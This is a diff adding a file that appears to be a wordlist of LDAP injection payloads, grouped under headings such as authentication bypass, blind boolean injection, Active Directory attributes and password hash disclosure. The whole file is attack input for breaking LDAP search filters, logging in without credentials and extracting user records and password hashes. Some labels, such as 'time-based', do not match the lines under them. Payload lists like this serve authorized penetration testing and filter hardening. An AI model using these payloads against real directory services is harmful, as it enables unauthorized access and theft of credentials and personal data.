@@ -1,0 +1,220 @@
+# ============================================================
+# LDAP Injection Payloads
+# ============================================================
+# Covers: Blind LDAP, Boolean-based, Attribute-based,
+#         Search filter bypass, Authentication bypass
+# ============================================================
+
+# ----------------------------------------------------------
+# AUTHENTICATION BYPASS
+# ----------------------------------------------------------
+*
+*)(&
+*)(uid=*
+*)(uid=*))
+*)(|(uid=*
+*)(|(uid=*))
+*)(|(passwd=*
+*)(|(password=*)
+admin*
+admin*)(uid=*
+admin*)(|(uid=*
+admin)(userPassword=*
+admin)(userPassword=*)
+admin)(userPassword=*))
+admin)(|(password=*)
+admin)(|(password=*))
+admin)(&
+admin)(&)
+admin))(|(password=*
+admin))(|(password=*)
+admin)(|(userPassword=*
+admin)(|(userPassword=*)
+admin)(|(cn=*))
+admin)(|(sn=*))
+admin))(|(cn=*
+
+# ----------------------------------------------------------
+# WILDCARD / UNIVERSAL BYPASS
+# ----------------------------------------------------------
+*
+*()
+*)(&
+*)(&)
+*)(|(uid=*
+*)(|(cn=*
+*)(|(uid=*))
+*)(|(uid=*)(cn=*
+*)(|(uid=*)(cn=*))
+*)(uid=*)(cn=*
+*)(uid=*)(cn=*))
+*)(uid=*)(userPassword=*
+*)(userPassword=*
+*)(userPassword=*)
+*)(userPassword=*))
+*)(|(mail=*)
+*)(|(mail=*))
+*)(|(ou=*))
+*)(|(dc=*))
+
+# ----------------------------------------------------------
+# BLIND LDAP INJECTION (BOOLEAN-BASED)
+# ----------------------------------------------------------
+*)(uid=*))
+*)(!(uid=*))
+*)(uid=*)(!(uid=*))
+*)(uid=a*)
+*)(uid=a*))
+*)(uid=a*)(!(uid=a*))
+*)(uid=admin*)
+*)(uid=admin*))
+*)(uid=admin*)(!(uid=admin*))
+*)(|(uid=test))
+*)(&(uid=admin)(userPassword=admin))
+*)(&(uid=admin)(!(uid=admin)))
+*)(&(uid=*)(uid=*))
+*)(&(uid=*)(!(uid=*)))
+
+# ----------------------------------------------------------
+# TIME-BASED LDAP INJECTION
+# ----------------------------------------------------------
+*)(|(uid=*))
+*)((uid=*)(uid=*))
+*)(&(1=1))
+*)(&(1=2))
+*)(uid=*)(uid=*))
+*)(uid=*)(!(uid=*))
+
+# ----------------------------------------------------------
+# ATTRIBUTE TRAVERSAL / INFORMATION DISCLOSURE
+# ----------------------------------------------------------
+*)(uid=*
+*)(cn=*
+*)(sn=*
+*)(givenName=*
+*)(mail=*
+*)(userPassword=*
+*)(userPassword=*))
+*)(memberOf=*
+*)(member=*
+*)(objectClass=*
+*)(objectClass=*))
+*)(description=*
+*)(telephoneNumber=*
+*)(mobile=*
+*)(postalAddress=*
+*)(street=*
+*)(postalCode=*
+*)(l=*
+*)(st=*
+*)(co=*
+*)(c=*
+*)(o=*
+*)(ou=*
+*)(dc=*
+*)(uidNumber=*
+*)(gidNumber=*
+*)(homeDirectory=*
+*)(loginShell=*
+*)(shadowExpire=*
+*)(shadowFlag=*
+*)(shadowInactive=*
+*)(shadowLastChange=*
+*)(shadowMax=*
+*)(shadowMin=*
+*)(shadowWarning=*
+
+# ----------------------------------------------------------
+# SEARCH FILTER INJECTION
+# ----------------------------------------------------------
+*)(uid=*))(|(uid=*
+*)(uid=*))(|(uid=*)
+*)(uid=*))(|(password=*)
+*)(uid=*))(|(cn=*
+*)(uid=*))(|(cn=*)
+*)(uid=*))(|(sn=*
+*)(uid=*))(|(sn=*)
+*)(uid=*)(cn=*))
+*)(|(uid=*)(cn=*))
+*)(|(uid=*)(cn=*))
+*)(|(uid=*)(userPassword=*))
+*)(|(uid=*)(mail=*))
+
+# ----------------------------------------------------------
+# LDAP SEARCH FILTER SPECIAL CHARACTERS BYPASS
+# ----------------------------------------------------------
+*)(uid=*))%00
+*)(uid=*))%0a
+*)(uid=*))%0d
+*)(uid=*))%0d%0a
+*)(uid=*\u0000)
+*\u0000)(uid=*
+*\u0000)(uid=*))
+*\u0000)(uid=*))(|(uid=*
+*(uid=*)\u0000
+**(uid=*)
+**(uid=*))(uid=*)
+
+# ----------------------------------------------------------
+# WINDOWS AD / DOMAIN SPECIFIC
+# ----------------------------------------------------------
+*)(sAMAccountName=*
+*)(sAMAccountName=*))
+*)(sAMAccountName=admin*)
+*)(userPrincipalName=*
+*)(userPrincipalName=*))
+*)(memberOf=CN=Domain Admins,CN=Users,DC=domain,DC=com
+*)(objectCategory=person)
+*)(objectCategory=group)
+*)(adminCount=1)
+*)(adminCount=1))
+*)(servicePrincipalName=*
+*)(servicePrincipalName=*))
+
+# ----------------------------------------------------------
+# OPENLDAP SPECIFIC
+# ----------------------------------------------------------
+*)(entryDN=*
+*)(entryUUID=*
+*)(creatorsName=*
+*)(modifiersName=*
+*)(createTimestamp=*
+*)(modifyTimestamp=*
+*)(structuralObjectClass=*
+*)(hasSubordinates=*
+*)(subschemaSubentry=*
+
+# ----------------------------------------------------------
+# FILTER LOGIC MANIPULATION
+# ----------------------------------------------------------
+*)(!(uid=*))
+*)(&)
+*)(|)
+*)(!(cn=admin))(|(cn=admin)
+*)(!(cn=test))
+*)(&(cn=admin)(cn=test))
+*)(|(cn=admin)(cn=test))
+*)(&(uid=admin)(userPassword=admin))
+*)(&(uid=admin)(!(userPassword=admin)))
+*)(|(uid=admin)(uid=test))
+*)(&(1=1)(uid=*))
+*)(&(1=2)(uid=*))
+*)(|(1=1)(uid=*))
+*)(|(1=2)(uid=*))
+
+# ----------------------------------------------------------
+# PASSWORD / HASH DISCLOSURE
+# ----------------------------------------------------------
+*)(userPassword=*
+*)(userPassword=*))
+*)(userPassword=admin)
+*)(userPassword=admin))
+*)(userPassword=*)(uid=*
+*)(userPassword=*)(uid=*))
+*)(userPassword=*))(|(uid=*
+*)(userPassword=*))(|(uid=*)
+*)(userPassword={MD5}*
+*)(userPassword={SHA}*
+*)(userPassword={SSHA}*
+*)(userPassword={CRYPT}*
+*)(userPassword={PLAIN}*
